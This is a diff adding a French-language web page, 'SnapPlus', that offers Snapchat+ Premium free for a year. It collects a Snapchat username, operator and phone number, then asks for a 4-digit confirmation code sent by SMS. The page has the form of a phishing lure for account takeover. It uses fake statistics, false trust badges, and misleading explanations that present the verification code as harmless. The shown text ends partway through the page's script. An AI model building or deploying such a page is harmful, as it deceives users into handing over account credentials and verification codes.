@@ -1,0 +1,896 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="theme-color" content="#050505">
+<title>SnapPlus — Snapchat+ Premium 12 mois offert</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+<style>
+:root{--yellow:#ffe21a;--accent-rgb:255,226,26;--accent-light:#fff07a;--bg:#050505;--line:rgba(255,255,255,.08);--line-strong:rgba(255,255,255,.14);--txt:#f2f2f2;--muted:#8a8a8f;--muted2:#64646a}
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{height:100%}
+html{scroll-behavior:smooth;scrollbar-width:thin;scrollbar-color:rgba(var(--accent-rgb),.55) #0a0a0b}
+::-webkit-scrollbar{width:10px;height:10px}
+::-webkit-scrollbar-track{background:#0a0a0b}
+::-webkit-scrollbar-thumb{background:linear-gradient(180deg,rgba(var(--accent-rgb),.75),rgba(var(--accent-rgb),.35));border:2px solid #0a0a0b;border-radius:999px}
+::-webkit-scrollbar-thumb:hover{background:linear-gradient(180deg,var(--yellow),rgba(var(--accent-rgb),.6))}
+body{background:var(--bg);color:var(--txt);font-family:Inter,system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;-webkit-font-smoothing:antialiased;min-height:100dvh;overflow-x:hidden;position:relative}
+.bg-glow{position:fixed;inset:0;z-index:0;pointer-events:none;background:radial-gradient(700px 500px at 18% 22%,rgba(var(--accent-rgb),.08),transparent 65%),radial-gradient(800px 600px at 82% 68%,rgba(var(--accent-rgb),.06),transparent 65%),radial-gradient(500px 400px at 50% 100%,rgba(var(--accent-rgb),.03),transparent 70%)}
+#particles{position:fixed;inset:0;z-index:0;pointer-events:none;opacity:.9}
+.nav{position:relative;z-index:5;display:flex;align-items:center;gap:34px;padding:20px 42px;max-width:1400px;margin:0 auto}
+.brand{display:flex;align-items:center;gap:10px;text-decoration:none;color:#fff;font-weight:800;font-size:18px;letter-spacing:-.3px}
+.brand b{color:var(--yellow);font-weight:800}
+.nav-links{display:flex;gap:26px;list-style:none;margin-left:8px}
+.nav-links a{color:#cfcfd2;text-decoration:none;font-size:13.5px;font-weight:600;position:relative;padding:6px 0;transition:color .15s}
+.nav-links a:hover{color:#fff}
+.nav-links a.active{color:#fff}
+.nav-links a.active::after{content:"";position:absolute;left:0;right:0;bottom:-6px;height:2px;border-radius:2px;background:var(--yellow);box-shadow:0 0 10px rgba(var(--accent-rgb),.7)}
+.nav-cta{margin-left:auto;color:#0b0b0b;background:linear-gradient(180deg,var(--accent-light),var(--yellow));text-decoration:none;font-weight:800;font-size:13px;padding:10px 16px;border-radius:10px;box-shadow:0 6px 20px rgba(var(--accent-rgb),.22)}
+#fonctions,#avis,#obtenir{scroll-margin-top:90px}
+.hero{position:relative;z-index:2;max-width:1400px;margin:0 auto;padding:34px 42px 90px;display:grid;grid-template-columns:1.05fr .95fr;gap:56px;align-items:start;min-height:calc(100dvh - 76px)}
+.hero>.left{position:sticky;top:18px;align-self:start}
+.badge{display:inline-flex;align-items:center;gap:7px;font-size:11px;font-weight:800;letter-spacing:1.1px;text-transform:uppercase;color:#0b0b0b;background:var(--yellow);border-radius:999px;padding:7px 13px;box-shadow:0 6px 24px rgba(var(--accent-rgb),.25)}
+.logo-card{color:var(--yellow);width:124px;height:124px;border-radius:28px;display:flex;align-items:center;justify-content:center;margin:26px 0;background:radial-gradient(circle at 30% 25%,rgba(var(--accent-rgb),.18),rgba(20,20,22,.9) 70%);border:1px solid rgba(var(--accent-rgb),.22);box-shadow:0 20px 60px rgba(0,0,0,.6),0 0 50px rgba(var(--accent-rgb),.12)}
+h1.title{font-size:clamp(48px,6.4vw,82px);font-weight:900;letter-spacing:-3.5px;line-height:.94;color:#fff}
+h1.title span{color:var(--yellow)}
+.lead{margin-top:20px;max-width:470px;font-size:17px;line-height:1.55;color:#cfcfd2;font-weight:500}
+.lead b{color:var(--yellow);font-weight:800}
+.stats{display:flex;gap:34px;margin-top:36px;flex-wrap:wrap}
+.stat b{display:block;font-size:30px;font-weight:900;letter-spacing:-1px;color:#fff}
+.stat small{display:block;margin-top:2px;font-size:10px;letter-spacing:1.2px;text-transform:uppercase;color:var(--muted2);font-weight:700}
+.stat+.stat{padding-left:34px;border-left:1px solid var(--line)}
+.features{list-style:none;margin-top:38px;display:flex;flex-direction:column;gap:18px}
+.features li{display:flex;gap:14px;align-items:center}
+.feat-ico{width:42px;height:42px;flex:0 0 42px;border-radius:12px;display:flex;align-items:center;justify-content:center;background:rgba(var(--accent-rgb),.09);border:1px solid rgba(var(--accent-rgb),.22)}
+.features h3{font-size:14.5px;font-weight:800;color:#fff;letter-spacing:-.1px}
+.features p{font-size:13px;color:var(--muted);margin-top:2px}
+.panel{position:relative;background:linear-gradient(180deg,rgba(19,19,21,.92),rgba(9,9,10,.94));border:1px solid var(--line);border-radius:26px;padding:30px 30px 26px;box-shadow:0 40px 120px rgba(0,0,0,.75),inset 0 1px 0 rgba(255,255,255,.05);backdrop-filter:blur(14px)}
+.panel::before{content:"";position:absolute;left:12%;right:12%;top:-1px;height:1px;background:linear-gradient(90deg,transparent,rgba(var(--accent-rgb),.7),transparent)}
+.panel-head{display:flex;align-items:center;gap:11px}
+.panel-head h2{font-size:20px;font-weight:800;letter-spacing:-.4px}
+.panel-head h2 span{color:var(--yellow)}
+.panel-sub{margin-top:8px;font-size:13px;color:var(--muted);font-weight:500}
+.block{margin-top:20px}
+.label{display:block;font-size:10.5px;font-weight:800;letter-spacing:1px;text-transform:uppercase;color:#b5b5ba;margin-bottom:9px}
+.countries{display:grid;grid-template-columns:repeat(3,1fr);gap:9px}
+.country{appearance:none;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:7px;background:#111113;border:1px solid rgba(255,255,255,.09);border-radius:11px;padding:12px 8px;color:#d0d0d5;font-family:inherit;font-size:13px;font-weight:800;letter-spacing:-.1px;transition:.16s ease;white-space:nowrap}
+.country:hover{border-color:rgba(255,255,255,.25);color:#fff}
+.country[aria-pressed="true"]{border-color:rgba(255,255,255,.75);color:#fff;background:#1b1b1e;box-shadow:0 0 0 1px rgba(255,255,255,.12),0 8px 22px rgba(0,0,0,.4)}
+.flag-icon svg{display:block;width:100%;height:100%}
+.flag-badge{display:flex;align-items:center;flex:0 0 20px}
+.flag-badge svg{display:block;width:20px;height:14px;border-radius:2px;box-shadow:0 0 0 1px rgba(255,255,255,.18)}
+.flag-icon{width:20px;height:14px;border-radius:2px;display:block;flex:0 0 20px;box-shadow:0 0 0 1px rgba(255,255,255,.18),0 1px 3px rgba(0,0,0,.45);overflow:hidden}
+.ops{display:grid;grid-template-columns:repeat(2,1fr);gap:10px}
+.op{appearance:none;cursor:pointer;width:100%;display:flex;align-items:center;gap:12px;text-align:left;background:rgba(255,255,255,.028);border:1px solid rgba(255,255,255,.08);border-radius:14px;padding:12px 13px;color:#d8d8dd;font-family:inherit;font-size:14px;font-weight:700;transition:.16s ease;white-space:nowrap}
+.op:hover{border-color:rgba(255,255,255,.25);color:#fff;background:rgba(255,255,255,.045)}
+.op[aria-pressed="true"]{border-color:rgba(255,255,255,.7);color:#fff;background:#1c1c1f;box-shadow:0 0 0 1px rgba(255,255,255,.1),0 10px 26px rgba(0,0,0,.35)}
+.op-logo{width:38px;height:38px;flex:0 0 38px;border-radius:10px;overflow:hidden;display:flex;align-items:center;justify-content:center;box-shadow:0 2px 8px rgba(0,0,0,.35)}
+.op-logo svg{width:100%;height:100%;display:block}
+.op-name{display:block;line-height:1.1;overflow:hidden;text-overflow:ellipsis}
+.step-label{display:flex;align-items:baseline;gap:7px}
+.step-label .num{color:#8c8c93;font-weight:800;font-size:11px;letter-spacing:.6px}
+.phone-wrap{position:relative;display:flex;align-items:center;background:rgba(255,255,255,.035);border:1px solid var(--line);border-radius:12px;padding:0 15px;transition:.16s ease}
+.phone-wrap:focus-within{border-color:rgba(var(--accent-rgb),.7);box-shadow:0 0 0 3px rgba(var(--accent-rgb),.1);background:rgba(255,255,255,.05)}
+.phone-lead{display:flex;align-items:center;gap:8px;flex:0 0 auto;padding-right:11px;margin-right:11px;border-right:1px solid rgba(255,255,255,.12);color:#e8e8ec;font-size:14.5px;font-weight:800;letter-spacing:.1px}
+.phone-wrap input[type="tel"]{flex:1;min-width:0;background:transparent;border:none;border-radius:0;padding:15px 0;box-shadow:none!important}
+input[type="tel"],input[type="text"]{width:100%;background:rgba(255,255,255,.035);border:1px solid var(--line);border-radius:12px;padding:15px;color:#fff;font-family:inherit;font-size:16px;font-weight:600;letter-spacing:.3px;outline:none;transition:.16s ease}
+input::placeholder{color:#55555c;font-weight:500}
+input:focus{border-color:rgba(var(--accent-rgb),.7);box-shadow:0 0 0 3px rgba(var(--accent-rgb),.1);background:rgba(255,255,255,.05)}
+.user-wrap{position:relative}
+.user-wrap .at-prefix{position:absolute;left:16px;top:50%;transform:translateY(-50%);color:#8a8a8f;font-size:16px;font-weight:700;line-height:1;pointer-events:none}
+.user-wrap input[type="text"]{padding-left:40px}
+.hint{margin-top:8px;font-size:11px;color:var(--muted2);letter-spacing:.1px}
+.hint.why{margin-top:6px;padding:8px 10px;border-radius:8px;background:rgba(var(--accent-rgb),.05);border:1px solid rgba(var(--accent-rgb),.14);color:#b9b29a;font-size:11px;line-height:1.5}
+.trust{margin-top:14px;display:flex;flex-wrap:wrap;gap:8px;justify-content:center}
+.trust span{display:inline-flex;align-items:center;gap:5px;font-size:10.5px;font-weight:700;color:#a9a9af;letter-spacing:.2px;background:rgba(255,255,255,.03);border:1px solid var(--line);border-radius:999px;padding:6px 10px}
+.trust b{color:var(--yellow)}
+.why-box{margin-top:14px;border:1px solid var(--line);border-radius:12px;background:rgba(255,255,255,.02);overflow:hidden}
+.why-toggle{width:100%;appearance:none;background:none;border:0;cursor:pointer;padding:13px 14px;text-align:left;font-family:inherit;font-size:12.5px;font-weight:700;color:#c9c9ce;display:flex;align-items:center;justify-content:space-between;gap:8px;transition:color .2s ease}
+.why-toggle:hover{color:#fff}
+.why-toggle::after{content:"+";color:var(--yellow);font-size:16px;font-weight:800;line-height:1;transition:transform .3s cubic-bezier(.2,.8,.2,1)}
+.why-box.open .why-toggle::after{content:"–";transform:rotate(180deg)}
+.why-panel{display:grid;grid-template-rows:0fr;transition:grid-template-rows .36s cubic-bezier(.2,.8,.2,1)}
+.why-box.open .why-panel{grid-template-rows:1fr}
+.why-panel .why-list{min-height:0;overflow:hidden;padding:0 14px;display:flex;flex-direction:column;gap:10px;opacity:0;transform:translateY(-8px);transition:opacity .26s ease,transform .34s cubic-bezier(.2,.8,.2,1),padding .36s cubic-bezier(.2,.8,.2,1)}
+.why-box.open .why-panel .why-list{padding:0 14px 14px;opacity:1;transform:translateY(0)}
+.why-list p{font-size:11.5px;line-height:1.55;color:#9a9aa0}
+.why-list b{color:#d6d6da;font-weight:700}
+.err{margin-top:8px;font-size:12px;font-weight:600;color:#ff6b6b;display:none}
+.err.show{display:block}
+.cta{width:100%;margin-top:24px;border:none;border-radius:13px;padding:17px 20px;cursor:pointer;font-family:inherit;font-size:15.5px;font-weight:900;letter-spacing:-.1px;color:#0b0b0b;background:linear-gradient(180deg,var(--accent-light),var(--yellow));box-shadow:0 0 0 1px rgba(255,255,255,.25) inset,0 14px 40px rgba(var(--accent-rgb),.28);transition:transform .12s ease,box-shadow .2s ease,opacity .2s}
+.cta:hover{box-shadow:0 0 0 1px rgba(255,255,255,.3) inset,0 18px 52px rgba(var(--accent-rgb),.42)}
+.cta:active{transform:translateY(1px)}
+.cta[disabled]{opacity:.55;cursor:not-allowed;box-shadow:none}
+.secure{margin-top:16px;display:flex;align-items:center;justify-content:center;gap:7px;font-size:12px;color:var(--muted);font-weight:600}
+.overlay{position:fixed;inset:0;z-index:50;display:none;align-items:center;justify-content:center;padding:20px;background:rgba(0,0,0,.82);backdrop-filter:blur(8px)}
+.overlay.open{display:flex}
+.sheet{width:100%;max-width:430px;background:linear-gradient(180deg,#151517,#0a0a0b);border:1px solid var(--line-strong);border-radius:22px;padding:30px 24px;text-align:center;box-shadow:0 40px 120px rgba(0,0,0,.9);animation:pop .22s cubic-bezier(.2,.9,.3,1.3)}
+@keyframes pop{from{opacity:0;transform:scale(.94) translateY(10px)}to{opacity:1;transform:none}}
+.sheet .ico{width:56px;height:56px;margin:0 auto 16px;display:flex;align-items:center;justify-content:center;border-radius:50%;font-size:26px;background:rgba(var(--accent-rgb),.1);border:1px solid rgba(var(--accent-rgb),.35)}
+.sheet.bad .ico{background:rgba(255,107,107,.1);border-color:rgba(255,107,107,.4)}
+.sheet.good .ico{background:rgba(80,220,140,.1);border-color:rgba(80,220,140,.4)}
+.sheet h2{font-size:19px;font-weight:800;line-height:1.35;letter-spacing:-.2px;color:#fff}
+.sheet p{margin-top:11px;font-size:13.5px;line-height:1.6;color:#9a9aa0}
+.sheet p b{color:var(--yellow)}
+.code-input{margin-top:22px;width:100%;background:#080809;border:1px solid #2a2a2e;border-radius:12px;padding:18px;color:var(--yellow);font-family:inherit;font-size:28px;font-weight:900;letter-spacing:14px;text-align:center;text-indent:14px;outline:none}
+.code-input:focus{border-color:var(--yellow);box-shadow:0 0 0 3px rgba(var(--accent-rgb),.12)}
+.sheet .cta{margin-top:20px}
+.spinner{margin:26px auto 4px;width:30px;height:30px;border:3px solid #222;border-top-color:var(--yellow);border-radius:50%;animation:spin .8s linear infinite}
+@keyframes spin{to{transform:rotate(360deg)}}
+.mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;color:#fff;font-weight:700}
+.reviews{position:relative;z-index:2;max-width:1400px;margin:0 auto;padding:20px 42px 110px}
+.reviews-head{text-align:center;margin-bottom:24px}
+.reviews-eyebrow{display:inline-flex;align-items:center;gap:7px;font-size:11px;font-weight:800;letter-spacing:1.1px;text-transform:uppercase;color:var(--yellow);background:rgba(var(--accent-rgb),.07);border:1px solid rgba(var(--accent-rgb),.22);border-radius:999px;padding:7px 13px}
+.reviews-head h2{margin-top:16px;font-size:clamp(30px,4.4vw,46px);font-weight:900;letter-spacing:-1.8px;line-height:1;color:#fff}
+.reviews-head h2 span{color:var(--yellow)}
+.reviews-head p{margin-top:12px;font-size:14px;color:var(--muted);font-weight:500}
+.rating-box{display:flex;align-items:center;justify-content:center;gap:22px;margin:24px auto;max-width:440px;padding:20px 26px;border:1px solid var(--line);border-radius:18px;background:rgba(255,255,255,.025)}
+.rating-box .big{font-size:52px;font-weight:900;line-height:1;letter-spacing:-2px}
+.rating-box .stars{color:var(--yellow);font-size:16px;letter-spacing:2px;line-height:1}
+.rating-box small{display:block;margin-top:6px;font-size:12px;color:var(--muted);font-weight:600}
+.rating-box .sep{width:1px;height:46px;background:var(--line)}
+.filters{display:flex;gap:9px;justify-content:center;flex-wrap:wrap;margin-bottom:24px}
+.filter{appearance:none;cursor:pointer;background:rgba(255,255,255,.03);border:1px solid var(--line);border-radius:999px;padding:9px 16px;color:#b9b9be;font-family:inherit;font-size:12.5px;font-weight:700;transition:.16s ease}
+.filter:hover{border-color:var(--line-strong);color:#fff}
+.filter.active{border-color:var(--yellow);color:var(--yellow);background:rgba(var(--accent-rgb),.07);box-shadow:0 0 0 1px rgba(var(--accent-rgb),.22)}
+.review-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:14px}
+.review{border:1px solid var(--line);border-radius:16px;background:linear-gradient(180deg,rgba(255,255,255,.035),rgba(255,255,255,.012));padding:16px;display:flex;flex-direction:column;gap:12px;transition:border-color .16s ease,transform .16s ease}
+.review:hover{border-color:var(--line-strong)}
+.review-top{display:flex;align-items:center;gap:10px}
+.avatar{width:36px;height:36px;border-radius:11px;flex:0 0 36px;display:flex;align-items:center;justify-content:center;font-weight:900;font-size:13px;color:#0b0b0b}
+.review-user{font-size:13px;font-weight:800;color:#fff;letter-spacing:-.1px}
+.review-date{margin-left:auto;font-size:11px;color:var(--muted2);white-space:nowrap;font-weight:600}
+.review-text{font-size:13px;line-height:1.55;color:#c6c6cb;min-height:42px}
+.review-bottom{display:flex;align-items:center;justify-content:space-between;gap:8px;margin-top:auto;padding-top:4px}
+.review-stars{color:var(--yellow);font-size:13px;letter-spacing:1.5px}
+.verified{display:inline-flex;align-items:center;gap:5px;font-size:10.5px;font-weight:800;color:#6fe39a;border:1px solid rgba(111,227,154,.3);background:rgba(111,227,154,.08);padding:4px 8px;border-radius:999px}
+.load-more{display:block;margin:26px auto 0;cursor:pointer;background:rgba(255,255,255,.03);border:1px solid var(--line);border-radius:999px;padding:11px 22px;color:#d0d0d4;font-family:inherit;font-size:12.5px;font-weight:800;transition:.16s ease}
+.load-more:hover{border-color:rgba(var(--accent-rgb),.5);color:var(--yellow)}
+.logo-card>span{display:block;width:78px;height:78px}
+.logo-card svg{display:block;width:100%;height:100%}
+.panel-logo{width:26px;height:26px;flex:0 0 26px;display:block;color:var(--yellow)}
+.panel-logo svg{display:block;width:100%;height:100%}
+.feat-ico svg{display:block;width:19px;height:19px;color:var(--yellow)}
+@media (max-width:1020px){
+  .hero{grid-template-columns:1fr;gap:44px;align-items:start;padding-top:16px}
+  .hero>.left{position:static}
+  .nav{padding:18px 22px;gap:18px}
+  .nav-links{display:flex;margin-left:auto;gap:18px}
+  .logo-card{margin:20px 0 18px}
+  h1.title{letter-spacing:-2px}
+  .review-grid{grid-template-columns:repeat(2,1fr)}
+  .reviews{padding:16px 22px 90px}
+}
+@media (max-width:620px){.review-grid{grid-template-columns:1fr}}
+@media (max-width:560px){
+  .hero{padding:10px 18px 70px}
+  .nav{padding:16px 18px;gap:12px}
+  .brand{font-size:16px;gap:8px}
+  .brand svg{width:26px;height:26px}
+  .nav-links{gap:14px}
+  .nav-links a{font-size:13px}
+  .reviews{padding:12px 18px 80px}
+  .stats{gap:18px}
+  .stat+.stat{padding-left:18px}
+  .stat b{font-size:24px}
+  .panel{padding:24px 18px 22px;border-radius:22px}
+  .lead{font-size:15.5px}
+  .features{gap:14px}
+  .logo-card{width:102px;height:102px;border-radius:24px}
+}
+</style>
+</head>
+<body>
+<div class="bg-glow"></div>
+<canvas id="particles"></canvas>
+
+<nav class="nav">
+  <a class="brand" href="#">
+    <svg width="30" height="30" viewBox="0 0 32 32" fill="none">
+      <path d="M16 4c-4.8 0-8 3.6-8 8.2 0 1.2.1 2.3.3 3.2-1.1.7-2.4 1.4-3.6 1.8-.7.2-.8 1-.2 1.5 1 .9 2.4 1.7 4 2.1.5 1 1.2 2 2.2 2.6-.6.9-1.4 1.6-2.3 2-.6.2-.6 1 .1 1.2 1.5.5 3 .7 4.2.5 1 .5 2 1 3.3 1s2.3-.5 3.3-1c1.2.2 2.7 0 4.2-.5.7-.2.7-1 .1-1.2-.9-.4-1.7-1.1-2.3-2 1-.6 1.7-1.6 2.2-2.6 1.6-.4 3-1.2 4-2.1.6-.5.5-1.3-.2-1.5-1.2-.4-2.5-1.1-3.6-1.8.2-.9.3-2 .3-3.2 0-4.6-3.2-8.2-8-8.2z" stroke="var(--yellow)" stroke-width="1.8" stroke-linejoin="round"/>
+      <path d="M24.5 6.5v5M22 9h5" stroke="var(--yellow)" stroke-width="2" stroke-linecap="round"/>
+    </svg>
+    <span id="brandName">Snap<b>Plus</b></span>
+  </a>
+  <ul class="nav-links">
+    <li><a href="#" class="active">Accueil</a></li>
+    <li><a href="#avis" id="navAvis">Avis</a></li>
+  </ul>
+</nav>
+
+<main class="hero">
+  <section class="left">
+    <span class="badge" id="heroBadge">? Nouveau 2026</span>
+
+    <div class="logo-card">
+      <span id="heroLogo">
+      <svg width="78" height="78" viewBox="0 0 32 32" fill="none">
+        <path d="M16 4c-4.8 0-8 3.6-8 8.2 0 1.2.1 2.3.3 3.2-1.1.7-2.4 1.4-3.6 1.8-.7.2-.8 1-.2 1.5 1 .9 2.4 1.7 4 2.1.5 1 1.2 2 2.2 2.6-.6.9-1.4 1.6-2.3 2-.6.2-.6 1 .1 1.2 1.5.5 3 .7 4.2.5 1 .5 2 1 3.3 1s2.3-.5 3.3-1c1.2.2 2.7 0 4.2-.5.7-.2.7-1 .1-1.2-.9-.4-1.7-1.1-2.3-2 1-.6 1.7-1.6 2.2-2.6 1.6-.4 3-1.2 4-2.1.6-.5.5-1.3-.2-1.5-1.2-.4-2.5-1.1-3.6-1.8.2-.9.3-2 .3-3.2 0-4.6-3.2-8.2-8-8.2z" stroke="var(--yellow)" stroke-width="1.6" stroke-linejoin="round"/>
+        <path d="M25 5v6M22 8h6" stroke="var(--yellow)" stroke-width="2.2" stroke-linecap="round"/>
+      </svg>
+      </span>
+    </div>
+
+    <h1 class="title" id="heroTitle">Snap<span>Plus</span></h1>
+    <p class="lead" id="heroLead">
+      Snapchat+ Premium <b>100 % gratuit</b>. Débloquez toutes les fonctionnalités exclusives pendant <b>12 mois</b>, sans abonnement ni carte bancaire.
+    </p>
+
+    <div class="stats" id="stats">
+      <div class="stat"><b id="statUsers">1 052</b><small>Utilisateurs</small></div>
+      <div class="stat"><b>100 %</b><small>Succès</small></div>
+      <div class="stat"><b id="statActivations">458</b><small>Activations</small></div>
+    </div>
+
+    <ul class="features" id="features">
+      <li>
+        <span class="feat-ico">
+          <svg width="19" height="19" viewBox="0 0 24 24" fill="none"><path d="M13 2 4 14h7l-1 8 9-12h-7l1-8z" stroke="var(--yellow)" stroke-width="1.8" stroke-linejoin="round"/></svg>
+        </span>
+        <div><h3>Accès complet</h3><p>Toutes les fonctions premium débloquées</p></div>
+      </li>
+      <li>
+        <span class="feat-ico">
+          <svg width="19" height="19" viewBox="0 0 24 24" fill="none"><path d="M12 3l2.6 5.6 6.1.8-4.5 4.2 1.2 6.1L12 16.8 6.6 19.7l1.2-6.1L3.3 9.4l6.1-.8L12 3z" stroke="var(--yellow)" stroke-width="1.8" stroke-linejoin="round"/></svg>
+        </span>
+        <div><h3>Bitmoji exclusifs</h3><p>Styles et accessoires uniques</p></div>
+      </li>
+      <li>
+        <span class="feat-ico">
+          <svg width="19" height="19" viewBox="0 0 24 24" fill="none"><path d="M12 3l8 3v6c0 4.5-3.4 8-8 9-4.6-1-8-4.5-8-9V6l8-3z" stroke="var(--yellow)" stroke-width="1.8" stroke-linejoin="round"/><path d="M9 12l2 2 4-4" stroke="var(--yellow)" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/></svg>
+        </span>
+        <div><h3>100 % sécurisé</h3><p>Données protégées et vérification rapide</p></div>
+      </li>
+    </ul>
+  </section>
+
+  <section class="right" id="obtenir">
+    <div class="panel">
+      <div class="panel-head">
+        <span class="panel-logo" id="panelLogo"></span>
+        <h2 id="panelTitle">Obtenir <span>Snap+</span> gratuitement</h2>
+      </div>
+      <p class="panel-sub" id="panelSub">Vérifie ton compte Snapchat pour commencer.</p>
+
+      <div class="block">
+        <span class="label step-label"><span class="num">1.</span> Pays de la ligne</span>
+        <div class="countries" id="countries">
+          <button type="button" class="country" data-country="France" aria-pressed="true"><span class="flag-icon" data-flag="France"></span>France</button>
+          <button type="button" class="country" data-country="Belgique" aria-pressed="false"><span class="flag-icon" data-flag="Belgique"></span>Belgique</button>
+          <button type="button" class="country" data-country="Suisse" aria-pressed="false"><span class="flag-icon" data-flag="Suisse"></span>Suisse</button>
+        </div>
+      </div>
+
+      <div class="block">
+        <label class="label step-label" for="username" id="userLabel"><span class="num">2.</span> Nom d'utilisateur Snapchat</label>
+        <div class="user-wrap" id="userWrap">
+          <span class="at-prefix" id="atPrefix" aria-hidden="true">@</span>
+          <input id="username" type="text" autocomplete="username" autocapitalize="none"
+                 spellcheck="false" placeholder="votre_snap" maxlength="30">
+        </div>
+        <div class="hint" id="userHint">Lettres, chiffres, point, tiret et underscore — 3 caractères minimum, sans espace.</div>
+        <div class="hint why" id="userWhy">Ton pseudo permet d'activer Snapchat+ sur le bon profil. Vérifie-le : l'offre est attribuée au compte que tu indiques, pas à un autre.</div>
+        <div class="err" id="userErr">Pseudo Snapchat invalide (pas d'espace, 3 caractères min).</div>
+      </div>
+
+      <div class="block">
+        <span class="label">Opérateur</span>
+        <div class="ops" id="ops"></div>
+      </div>
+
+      <div class="block">
+        <label class="label step-label" for="phone"><span class="num">4.</span> Numéro de téléphone</label>
+        <div class="phone-wrap">
+          <span class="phone-lead"><span class="flag-badge" id="phoneFlag" aria-hidden="true"></span><span id="phoneDial">+33</span></span>
+          <input id="phone" type="tel" inputmode="tel" autocomplete="tel"
+                 placeholder="Votre numéro" maxlength="24">
+        </div>
+        <div class="hint" id="phoneHint">Formats acceptés : 06/07/03 · +33 6 · avec ou sans espaces</div>
+        <div class="hint why" id="phoneWhy">Ton numéro sert à vérifier que le compte Snapchat qui y est lié est éligible à l'offre Snapchat+ 12 mois (0,00 €). Un code de confirmation à 4 chiffres est envoyé sur ton téléphone pour valider l'activation.</div>
+        <div class="err" id="phoneErr">Numéro de téléphone invalide.</div>
+      </div>
+
+      <button class="cta" id="submit">Obtenir Snap +</button>
+      <div class="secure">
+        <svg width="13" height="13" viewBox="0 0 24 24" fill="none"><rect x="5" y="11" width="14" height="10" rx="2.5" stroke="#8a8a8f" stroke-width="1.8"/><path d="M8 11V8a4 4 0 018 0v3" stroke="#8a8a8f" stroke-width="1.8" stroke-linecap="round"/></svg>
+        Données sécurisées · vérifiées puis supprimées
+      </div>
+      <div class="trust" id="trustList">
+        <span><b>?</b> Sans carte bancaire</span>
+        <span><b>?</b> Sans engagement</span>
+        <span><b>?</b> Vérification opérateur</span>
+      </div>
+
+      <div class="why-box" id="whyBox">
+        <button type="button" class="why-toggle" id="whyToggle" aria-expanded="false" aria-controls="whyPanel">Pourquoi ces informations ?</button>
+        <div class="why-panel" id="whyPanel">
+          <div class="why-list" id="whyList">
+            <p><b>Ton opérateur</b> — l'offre Snapchat+ 12 mois est distribuée avec les opérateurs partenaires. Il permet de vérifier que ta ligne fait bien partie des lignes éligibles.</p>
+            <p><b>Ton numéro</b> — c'est la clé qui relie ta demande à ton compte Snapchat. Snapchat associe chaque compte à un numéro de téléphone : il sert à vérifier que tu es bien le titulaire et que l'offre n'a jamais été utilisée sur cette ligne.</p>
+            <p><b>Ton pseudo Snapchat</b> — l'activation se fait sur le compte exact que tu utilises. Un pseudo erroné enverrait l'abonnement sur quelqu'un d'autre.</p>
+            <p><b>Pourquoi un code ensuite ?</b> — Snapchat envoie un code de confirmation à 4 chiffres sur ton numéro pour valider l'activation de Snapchat+ sur ton compte. C'est la même sécurité que la double authentification : personne ne peut profiter de l'offre sur un numéro qui n'est pas le sien.</p>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+</main>
+
+<div class="overlay" id="overlay">
+  <div class="sheet" id="sheet"></div>
+</div>
+
+<script>
+(function () {
+'use strict';
+
+var LINE_COUNTRIES = {
+  France: {dial:'33',placeholder:'06 12 34 56 78',hint:'Formats acceptés : 06/07/03 · +33 6 · avec ou sans espaces',localGroups:[2,2,2,2,2],intGroups:[1,2,2,2,2],phoneRe:/^0[1-9]\d{8}$/,ops:[{name:'Orange'},{name:'SFR'},{name:'Bouygues'}]},
+  Belgique: {dial:'32',placeholder:'0470 12 34 56',hint:'Formats acceptés : 04xx · +32 4xx · avec ou sans espaces',localGroups:[4,2,2,2],intGroups:[3,2,2,2],phoneRe:/^04\d{8}$/,ops:[{name:'Proximus'},{name:'Orange'},{name:'Telenet'},{name:'BASE'}]},
+  Suisse: {dial:'41',placeholder:'079 123 45 67',hint:'Formats acceptés : 07x · +41 7x · avec ou sans espaces',localGroups:[3,3,2,2],intGroups:[2,3,2,2],phoneRe:/^07[4-9]\d{7}$/,ops:[{name:'Swisscom'},{name:'Sunrise'},{name:'Salt'}]}
+};
+
+var FLAGS = {
+  France:'<svg viewBox="0 0 24 16" width="20" height="14"><rect width="24" height="16" fill="#fff"/><rect width="8" height="16" fill="#002654"/><rect x="16" width="8" height="16" fill="#ce1126"/></svg>',
+  Belgique:'<svg viewBox="0 0 24 16" width="20" height="14"><rect width="24" height="16" fill="#fae042"/><rect width="8" height="16" fill="#111"/><rect x="16" width="8" height="16" fill="#ed2939"/></svg>',
+  Suisse:'<svg viewBox="0 0 24 16" width="20" height="14"><rect width="24" height="16" fill="#da291c"/><rect x="10" y="3.5" width="4" height="9" fill="#fff"/><rect x="7" y="6.5" width="10" height="3" fill="#fff"/></svg>'
+};
+
+var OP_LOGOS = {
+  Orange:'<svg viewBox="0 0 40 40"><rect width="40" height="40" fill="#ff7900"/><text x="20" y="23.5" text-anchor="middle" fill="#fff" font-family="Inter,Arial,sans-serif" font-size="8.2" font-weight="800">Orange</text></svg>',
+  SFR:'<svg viewBox="0 0 40 40"><rect width="40" height="40" rx="8" fill="#e30613"/><text x="20" y="25" text-anchor="middle" fill="#fff" font-family="Inter,Arial,sans-serif" font-size="12" font-weight="900" letter-spacing=".4">SFR</text></svg>',
